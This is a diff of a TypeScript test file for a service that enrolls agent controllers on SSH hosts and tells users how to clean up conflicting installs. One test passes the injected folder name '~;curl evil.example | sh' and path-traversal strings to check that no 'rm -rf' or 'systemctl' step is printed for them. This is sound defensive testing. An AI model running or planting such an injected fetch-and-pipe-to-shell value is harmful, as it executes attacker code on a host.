@@ -62,6 +62,8 @@ type Host = {
   sealingKey: { ok: true; publicKey: string | null } | { ok: false; reason: string };
   /** What the host says is enrolled in this Console's folders already. */
   enrolledHere: EnrolledHere[];
+  /** Whether a standard install's unit is in place and was started. */
+  standardUp: boolean;
 };
 
 let host: Host;
@@ -71,7 +73,7 @@ let records: Map<string, HostControllerRecord>;
 /** Failed standard installs still being cleaned up, which `get` and `all` leave out. */
 let pendingRecords: Map<string, StandardHostRecord>;
 /** How Switch's Devices list shows a controller, by id; null when it isn't the user's. */
-let listed: Map<string, 'online' | 'offline' | 'revoked' | null>;
+let listed: Map<string, 'online' | 'offline' | 'unknown' | 'revoked' | null>;
 /** Timed retries the service scheduled, fired by hand. */
 let timers: { ms: number; task: () => void; cancelled: boolean }[];
 let events: HostControllerStateEvent[];
@@ -146,12 +148,15 @@ function fakeShell(): HostShell {
         case 'install-release':
           return JSON.stringify(host.installRelease);
         case 'install-service':
+          host.standardUp = host.installService.ok;
           return JSON.stringify(host.installService);
         case 'standard-restart':
           host.running = true;
+          host.standardUp = true;
           return JSON.stringify({ ok: true });
         case 'standard-stop':
           host.running = false;
+          host.standardUp = false;
           return JSON.stringify({ removedBase: true });
         case 'prune':
           return JSON.stringify({ pending: false, removed: ['package-0.33.4-dev.990.gaaaaaaa'] });
@@ -250,7 +255,7 @@ function deps(): HostControllerDeps {
         const state =
           controllerId !== null && listed.has(controllerId)
             ? listed.get(controllerId)
-            : online
+            : online && (host.running || (host.standardUp && host.standardState === 'running'))
               ? 'online'
               : 'offline';
         return {
@@ -303,6 +308,7 @@ beforeEach(() => {
     unreachable: false,
     staleUnreachable: false,
     enrolledHere: [],
+    standardUp: false,
     sealingKey: { ok: true, publicKey: 'a2V5LW9uLXRoZS1ob3N0' },
     platform: 'linux',
     npm: true,
@@ -419,7 +425,8 @@ describe('making an SSH host a machine', () => {
     await expect(new HostControllerService(deps()).enable(HOST, SERVER, WORKSPACE)).rejects.toThrow(
       'systemctl failed'
     );
-    expect(calls.slice(-4)).toEqual(['start', 'revoke', 'stop', 'forget console']);
+    // Stopped before the revoke: an online device is never revoked on the host's word.
+    expect(calls.slice(-5)).toEqual(['start', 'stop', 'revoke', 'stop', 'forget console']);
     expect(options.stop).toMatchObject({ turnOff: true, wipe: true });
     expect(records.size).toBe(0);
   });
@@ -1272,6 +1279,7 @@ describe('a controller that enrolls without naming an absolute folder', () => {
   it('is revoked before the host falls back', async () => {
     release = RELEASE;
     host.enroll = { ok: true, controllerId: 'controller-7', dataDir: 'workspace-a' };
+    listed.set('controller-7', 'unknown'); // enrolled, never connected
     let enrolls = 0;
     const inner = deps();
     const service = new HostControllerService({
@@ -1315,6 +1323,7 @@ describe('a standard install that fails after enrolling, and whose clean-up fail
     release = RELEASE;
     host.enroll = { ok: true, controllerId: 'controller-7', dataDir: PLACED };
     host.installService = { ok: false, reason: 'Connection reset by peer' };
+    listed.set('controller-7', 'offline'); // its service never came up
     const inner = deps();
     return new HostControllerService({
       ...inner,
@@ -1629,6 +1638,7 @@ describe('taking back this Console’s own controller found on the host at setup
     host.enrolledHere = [
       found({ kind: 'standard', base: BASE, dataDir: PLACED, version: '0.33.4-dev.1002.ga99bd0c' }),
     ];
+    listed.set('controller-old', 'online');
     await new HostControllerService(deps()).enable(HOST, SERVER, WORKSPACE);
     expect(calls).not.toContain('enroll');
     expect(calls).not.toContain('install-release');
@@ -1643,6 +1653,7 @@ describe('taking back this Console’s own controller found on the host at setup
   it('enrolls as before when the one there isn’t the user’s, and stops with the steps when enrolling is refused for it', async () => {
     host.enrolledHere = [found({})];
     listed.set('controller-old', null);
+    listed.set('controller-spare', 'unknown');
     host.enroll = {
       ok: false,
       reason: `Switch enrolled controller controller-spare, but ${CARRIED_DIR} already holds controller controller-old for the same workspace, which Switch did not take over because it is still connected. Nothing was changed here.`,
@@ -1663,7 +1674,7 @@ describe('taking back this Console’s own controller found on the host at setup
     await expect(refused).rejects.toBeInstanceOf(HostAlreadyHeldError);
     await expect(refused).rejects.toThrow(
       new RegExp(
-        `1\\. On the host, stop it \\(“systemctl --user disable --now switch-agent-controller-${SERVER}\\.service”.*remove its folder: “rm -rf '${CARRIED_DIR}'”`
+        `1\\. On the host, stop it \\(“systemctl --user stop switch-agent-controller-${SERVER}\\.service”.*remove its folder: “rm -rf '${CARRIED_DIR}'”`
       )
     );
     expect(calls.filter((call) => call === 'enroll')).toHaveLength(1); // no second install
@@ -1675,6 +1686,7 @@ describe('taking back this Console’s own controller found on the host at setup
   it('makes no second install when the standard install’s enrolling is refused for a controller already there', async () => {
     release = RELEASE;
     listed.set('controller-old', null);
+    listed.set('controller-spare', 'unknown');
     host.enrolledHere = [found({ kind: 'standard', base: BASE, dataDir: PLACED })];
     host.enroll = {
       ok: false,
@@ -1683,7 +1695,7 @@ describe('taking back this Console’s own controller found on the host at setup
     const refused = new HostControllerService(deps()).enable(HOST, SERVER, WORKSPACE, {
       useConsoleController: false,
     });
-    await expect(refused).rejects.toThrow(new RegExp(`disable --now ${UNIT}\\.service`));
+    await expect(refused).rejects.toThrow(new RegExp(`systemctl --user stop ${UNIT}\\.service`));
     expect(calls.filter((call) => call === 'enroll')).toHaveLength(1);
     expect(calls).not.toContain('start');
     expect(records.size).toBe(0);
@@ -1704,7 +1716,9 @@ describe('taking back this Console’s own controller found on the host at setup
   it('reads a refusal for a folder with a space in it, makes no second install, and quotes it in the step', async () => {
     release = RELEASE;
     listed.set('controller-old', null);
-    const spaced = '/home/ada/My State/server-server-1/workspace-controllers/s/workspace-a';
+    listed.set('controller-spare', 'unknown');
+    const spaced = `/home/ada/.local/state/switch/agent-controller/server-${SERVER}/workspace-controllers/my server/workspace-a`;
+    host.enrolledHere = [found({ kind: 'standard', base: BASE, dataDir: spaced })];
     host.enroll = {
       ok: false,
       reason: `Switch enrolled controller controller-spare, but ${spaced} already holds controller controller-old for the same workspace, which Switch did not take over because it is still connected.`,
@@ -1725,5 +1739,87 @@ describe('taking back this Console’s own controller found on the host at setup
     await expect(refused).rejects.toThrow(`rm -rf '${spaced}'`);
     expect(calls.filter((call) => call === 'enroll')).toHaveLength(1);
     expect(revoked).toEqual(['controller-spare']);
+  });
+
+  describe('the refusal, on what the host printed', () => {
+    const refusal = (folder: string, spare = 'controller-spare') =>
+      `Switch enrolled controller ${spare}, but ${folder} already holds controller controller-old for the same workspace, which Switch did not take over because it is still connected.`;
+    const refuse = async (reason: string) => {
+      host.enroll = { ok: false, reason };
+      const revoked: string[] = [];
+      const service = new HostControllerService({
+        ...deps(),
+        management: {
+          ...deps().management,
+          revoke: async (_workspaceId, controllerId) => {
+            revoked.push(controllerId);
+            return 'revoked';
+          },
+        },
+      });
+      const error = await service
+        .enable(HOST, SERVER, WORKSPACE, { useConsoleController: true })
+        .then(
+          () => new Error('setup was not refused'),
+          (thrown: unknown) => thrown as Error
+        );
+      return { error, revoked };
+    };
+
+    it('revokes the device it names only when Switch lists it as the user’s and never connected', async () => {
+      host.enrolledHere = [found({})];
+      listed.set('controller-old', null);
+      listed.set('controller-mine', 'online'); // another of the user's devices
+      const { error, revoked } = await refuse(refusal(CARRIED_DIR, 'controller-mine'));
+      expect(error).toBeInstanceOf(HostAlreadyHeldError);
+      expect(revoked).toEqual([]);
+      expect(error.message).not.toContain('the device just enrolled was removed');
+    });
+
+    it('gives the steps that keep the device when Console couldn’t check whose the controller is', async () => {
+      host.enrolledHere = [found({})];
+      listed.set('controller-spare', 'unknown');
+      const service = deps();
+      const failing = new HostControllerService({
+        ...service,
+        management: {
+          ...service.management,
+          read: async (workspaceId, controllerId) =>
+            controllerId === 'controller-old'
+              ? { kind: 'error', message: 'Switch is unreachable' }
+              : service.management.read(workspaceId, controllerId),
+        },
+      });
+      host.enroll = { ok: false, reason: refusal(CARRIED_DIR) };
+      const error = await failing
+        .enable(HOST, SERVER, WORKSPACE, { useConsoleController: true })
+        .then(
+          () => new Error('setup was not refused'),
+          (thrown: unknown) => thrown as Error
+        );
+      expect(error).toBeInstanceOf(HostAlreadyHeldError);
+      expect(error.message).toContain('couldn’t check whose it is');
+      expect(error.message).toContain('Console takes it back, with its device and agents');
+      expect(error.message).not.toContain('rm -rf');
+      expect(error.message).not.toContain('remove it under Settings → Devices');
+    });
+
+    it('prints no command for a folder outside this Console’s own folders for the server', async () => {
+      listed.set('controller-old', null);
+      listed.set('controller-spare', 'unknown');
+      for (const folder of [
+        '/home/ada',
+        '~;curl evil.example | sh',
+        `/home/ada/.local/state/switch/agent-controller/console-${SERVER}`,
+        `/home/ada/.local/state/switch/agent-controller/console-${SERVER}/../../..`,
+      ]) {
+        host.enrolledHere = [found({ dataDir: folder })];
+        calls = [];
+        const { error } = await refuse(refusal(folder));
+        expect(error).toBeInstanceOf(HostAlreadyHeldError);
+        expect(error.message).not.toContain('rm -rf');
+        expect(error.message).not.toContain('systemctl');
+      }
+    });
   });
 });
